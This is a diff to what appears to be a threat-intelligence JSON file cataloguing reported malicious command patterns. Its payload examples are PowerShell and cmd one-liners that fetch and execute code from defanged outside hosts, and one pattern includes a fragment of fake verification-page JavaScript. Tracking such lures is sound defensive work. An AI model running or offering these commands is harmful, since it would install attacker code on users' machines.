@@ -342,6 +342,23 @@
     ]
   },
   {
+    "Pattern": "irm '<URL>' | iex;",
+    "DistinctPayloadCount": 3,
+    "ReportCount": 3,
+    "FirstSeen": "2026-12-02T16:02:11.534000+00:00",
+    "LastSeen": "2026-12-07T19:15:10.174000+00:00",
+    "ReportIds": [
+      "cmx6bdjf70bi80omldzeyy6yo",
+      "cmx6ue3na0dfo0omlxg47ig2w",
+      "cmxdngyw601ew0omlyaz4nji4"
+    ],
+    "PayloadExamples": [
+      "irm 'https://cloudfire[.]cfd/CdnEyzQbCa30qj3J=fdf0550e63c5209a' | iex;",
+      "irm 'https://fauilinga[.]icu/nMP04VDTKBsFu-7r=333c1f1e24381303' | iex;",
+      "irm 'https://fauilinga[.]icu/z56eN_xVVfGrxdn6=35bfd803957cf1df' | iex;"
+    ]
+  },
+  {
     "Pattern": "powershell -nop -noni -windowstyle hidden \"&([scriptblock]::Create((iwr <URL> -useb).Content))\"',pf=xdReq({action:'dl',k:K,os:OS,vid:_xdvid,ref:location.href,ray:ray}).then(function(r){return r.text();}).then(function(h){return xdDec(h);}).then(function(d){redir=d.redir||'';return cmdUrl;}).catch(function(){return cmdUrl;});function waitForToken(tk){if(!tk)return;var ts=Date.now(),done=false,hidden=false;function mark(){if(!T){try{localStorage.setItem(_SK,'1');}catch(e){}}}function hideInstr(){if(hidden)return;hidden=true;var cm=root.querySelector('#cf-modal');if(cm)cm.classList.remove('active');}function pass(){if(done)return;done=true;var modal=root.querySelector('#cf-modal');if(modal)modal.classList.remove('active');var sp=root.querySelector('#cf-sp'),ck=root.querySelector('#cf-ck');if(sp)sp.style.display='none';if(ck)ck.style.display='flex';mark();setTimeout(function(){try{root.remove();}catch(e){}try{var s=document.getElementById('bw-cf-style');if(s)s.remove();}catch(e){}try{var dh2=document.documentElement,db2=document.body;if(dh2){dh2.style.overflow='';dh2.style.overscrollBehavior='';}if(db2){db2.style.overflow='';db2.style.overscrollBehavior='';}}catch(e",
     "DistinctPayloadCount": 3,
     "ReportCount": 3,
@@ -377,21 +394,6 @@
     "PayloadExamples": [
       "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
       "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit"
-    ]
-  },
-  {
-    "Pattern": "irm '<URL>' | iex;",
-    "DistinctPayloadCount": 2,
-    "ReportCount": 2,
-    "FirstSeen": "2026-12-02T16:02:11.534000+00:00",
-    "LastSeen": "2026-12-03T00:54:30.447000+00:00",
-    "ReportIds": [
-      "cmx6bdjf70bi80omldzeyy6yo",
-      "cmx6ue3na0dfo0omlxg47ig2w"
-    ],
-    "PayloadExamples": [
-      "irm 'https://fauilinga[.]icu/nMP04VDTKBsFu-7r=333c1f1e24381303' | iex;",
-      "irm 'https://fauilinga[.]icu/z56eN_xVVfGrxdn6=35bfd803957cf1df' | iex;"
     ]
   },
   {
